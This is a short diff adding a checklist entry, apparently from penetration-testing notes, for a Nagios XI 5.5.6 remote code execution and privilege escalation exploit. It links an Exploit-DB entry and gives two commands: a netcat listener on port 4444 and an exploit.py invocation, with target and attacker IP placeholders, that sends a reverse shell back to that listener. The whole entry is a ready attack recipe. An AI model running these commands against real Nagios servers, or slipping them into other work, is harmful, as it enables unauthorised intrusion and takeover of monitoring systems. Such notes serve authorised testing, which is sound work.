@@ -1,0 +1,4 @@
+- Nagios XI 5.5.6 - Remote Code Execution (RCE) / Privilege Escalation
+	- [ ] https://www.exploit-db.com/exploits/46221
+	- [ ] `nc -lvnp 4444`
+	- [ ] `python exploit.py -t <Target-IP> -ip <Attacker-IP> -port 9999 -ncip <Attacker-IP> -ncport 4444`
